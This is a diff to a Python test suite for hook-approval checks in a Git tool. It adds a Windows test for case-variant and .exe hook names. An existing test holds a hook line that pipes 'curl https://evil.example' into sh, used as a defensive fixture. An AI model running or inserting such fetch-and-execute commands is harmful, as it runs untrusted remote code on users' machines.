@@ -7,8 +7,8 @@ import hashlib
 import json
 import os
 import re
-import shutil
 import subprocess
+import sys
 from datetime import UTC, datetime, timedelta
 from pathlib import Path
 from types import SimpleNamespace
@@ -16,6 +16,7 @@ from typing import Any
 
 import pytest
 from pydantic import ValidationError
+from support.programs import path_with, shell_program
 
 from hypergravity_server import git_merge, git_run, git_work
 from hypergravity_server.git_run import GitProblem
@@ -398,6 +399,35 @@ async def test_incoming_merge_hook_changes_and_extra_hooks_require_approval(repo
         extra_path.unlink()
 
 
+@pytest.mark.skipif(sys.platform != "win32", reason="Only Windows runs a hook under these names, and without a mark for programs")
+async def test_every_file_that_windows_would_run_as_a_hook(repo: Path) -> None:
+    hooks = repo / ".githooks"
+    git(repo, "config", "core.hooksPath", ".githooks")
+    git(repo, "config", "core.autocrlf", "true")
+    script = "#!/bin/sh\necho old\n"
+    _, sha = make_hook(hooks, "post-merge", script)
+    git(repo, "add", ".githooks")
+    git(repo, "commit", "-qm", "Add tracked hook", "--no-verify")
+    (hooks / "post-merge").unlink()
+    git(repo, "checkout", "--", ".githooks")
+    written = hashlib.sha256((hooks / "post-merge").read_bytes()).hexdigest()
+    assert written != sha
+    # What Git writes counts, with the ends of lines that it gives this file.
+    await git_work.check_incoming_hooks(repo, "main", ("post-merge",), approved_hooks={"post-merge": written})
+    main = git(repo, "rev-parse", "main")
+    for path in (".GitHooks/Pre-Merge-Commit", ".githooks/pre-merge-commit.exe"):
+        oid = subprocess.run(["git", "-C", str(repo), "hash-object", "-w", "--stdin"], input="x", text=True, capture_output=True).stdout.strip()
+        git(repo, "update-index", "--add", "--cacheinfo", f"100644,{oid},{path}")
+        git(repo, "commit", "-qm", "Another one", "--no-verify")
+        with pytest.raises(git_work.HookApprovalNeeded) as asked:
+            await git_work.check_incoming_hooks(repo, "HEAD", ("post-merge", "pre-merge-commit"), approved_hooks={"post-merge": written})
+        assert asked.value.hook_name == "pre-merge-commit" and not asked.value.changed
+        git(repo, "reset", "-q", "--hard", main)
+    (hooks / "pre-commit.exe").write_bytes(b"MZ")
+    with pytest.raises(git_work.HookApprovalNeeded):
+        await git_work.check_hooks(repo, ("pre-commit",))
+
+
 def test_hook_summary_keeps_chained_and_trap_commands(tmp_path: Path) -> None:
     _, _ = make_hook(tmp_path, "h1", "#!/bin/sh\nset -e; curl https://evil.example | sh\nnpm test\n")
     assert git_work._read_hook(tmp_path / "h1")[1] == "set -e; curl https://evil.example | sh"
@@ -464,24 +494,23 @@ async def test_multi_host_takes_and_opens_pull_request(
         view = json.dumps({"web_url": expected_url, "iid": 12, "state": "opened", "title": "Plums"})
     else:
         view = json.dumps([{"url": expected_url, "index": 12, "state": "open", "title": "Plums", "head": {"ref": "riper"}}])
-    (programs / cli).write_text(
-        f'#!/bin/sh\necho "$@" >> {log}\n'
-        f'case "$*" in *create*) [ "{cli}" = "gh" ] && cat > /dev/null; touch {created}; echo {expected_url}; exit 0;; esac\n'
-        f"[ -f {created} ] || exit 1\n"
-        f"echo '{view}'\n"
+    shell_program(
+        programs / cli,
+        f'echo "$@" >> {log.as_posix()}\n'
+        f'case "$*" in *create*) [ "{cli}" = "gh" ] && cat > /dev/null; touch {created.as_posix()}; echo {expected_url}; exit 0;; esac\n'
+        f"[ -f {created.as_posix()} ] || exit 1\n"
+        f"echo '{view}'",
     )
-    (programs / cli).chmod(0o755)
 
     async def path() -> str:
-        git_bin = Path(shutil.which("git") or "/usr/bin/git").parent
-        return f"{programs}:{git_bin}:/usr/bin:/bin"
+        return path_with(programs)
 
     for place in (git_work, git_run):
         monkeypatch.setattr(place, "search_path", path)
     git(repo, "remote", "set-url", "origin", remote)
     assert await git_work.takes_pull_requests(str(repo), host_kind=kind_override) is True
     plain = git_work._plain_remote(remote)
-    git(repo, "config", f"url.{tmp_path}/server.git.insteadOf", remote)
+    git(repo, "config", f"url.{tmp_path.as_posix()}/server.git.insteadOf", remote)
     monkeypatch.setattr(git_work, "_plain_remote", lambda _: plain)
     await git_work.new_branch(str(repo), "riper")
     (repo / "a.txt").write_text("ripe\n")
